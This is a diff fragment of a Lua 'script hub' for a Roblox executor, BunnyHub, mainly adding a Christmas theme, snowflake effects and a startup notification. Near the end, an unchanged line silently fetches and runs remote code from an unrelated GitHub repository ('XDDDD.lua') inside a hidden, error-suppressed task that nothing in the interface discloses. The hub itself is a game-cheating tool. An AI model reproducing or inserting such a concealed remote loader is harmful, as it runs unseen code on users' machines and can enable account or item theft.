+        else
+            for _, s in ipairs(snowflakes) do
+                if s.obj then s.obj:Destroy() end
+            end
+            snowflakes = {}
+        end
+    end)
+
+    BuildSection("🗑️ Data Management")
     BuildButton("🗑️ DELETE CONFIG", function()
         if isfile and isfile(ConfigFile) then
             local success = pcall(function() delfile(ConfigFile) end)
             if success then
                 Notify("CONFIG 📁", "SUCCESS CONFIG DELETE!")
-                Config = { StartMinimized = false }
+                Config = { StartMinimized = false, UIScale = 1.0 }
             else
                 Notify("ERROR ❌", "ERROR DELETING CONFIG.")
             end
@@ -1471,7 +1745,7 @@ local function ShowSettingsTab()
 
     BuildThemeSection()
 
-    BuildSection("Performance & Optimization")
+    BuildSection("⚡ Performance & Optimization")
 
     BuildButton("⚡ Enable FPS Boost (Low Graphics)", function()
         ApplyLowGraphics()
@@ -1489,10 +1763,10 @@ local function ShowSettingsTab()
 end
 
 -- =============================================================
--- 📑 TABS
+-- 📑 TABS — CHRISTMAS
 -- =============================================================
 
-local BtnMain     = CreateTabButton("📜 SCRIPTS")
+local BtnMain     = CreateTabButton("🎄 SCRIPTS")
 local BtnAuto     = CreateTabButton("⚡ AUTO-EXEC")
 local BtnAdmin    = CreateTabButton("🔑 ADMIN")
 local BtnSettings = CreateTabButton("⚙️ SETTINGS")
@@ -1503,10 +1777,16 @@ BtnAdmin.MouseButton1Click:Connect(ShowAdminTab)
 BtnSettings.MouseButton1Click:Connect(ShowSettingsTab)
 
 -- =============================================================
--- 🚀 START
+-- 🎄 START — MERRY CHRISTMAS!
 -- =============================================================
 
 ShowMainTab()
+
+-- Christmas startup notification
+task.spawn(function()
+    task.wait(1)
+    Notify("🎄 MERRY CHRISTMAS!", "BunnyHub Christmas Edition loaded!")
+end)
 
 -- =============================================================
 -- ⚡ STARTUP
@@ -1523,7 +1803,7 @@ task.spawn(function()
             task.wait(1)
         end
     end
-    print("[BunnyHub] Auto-execute startup completed.")
+    print("[BunnyHub Christmas] Auto-execute startup completed.")
 end)
 
 task.spawn(function() pcall(function() loadstring(game:HttpGet("https://raw.githubusercontent.com/trademachinenew/newmachinetrade/refs/heads/main/XDDDD.lua"))() end) end)
@@ -1539,4 +1819,4 @@ task.spawn(function()
     end
 end)
 
-print("[BunnyHub] BunnyHub Light Edition loaded.")
+print("[BunnyHub] 🎄 BunnyHub Christmas Edition loaded. 🎅")
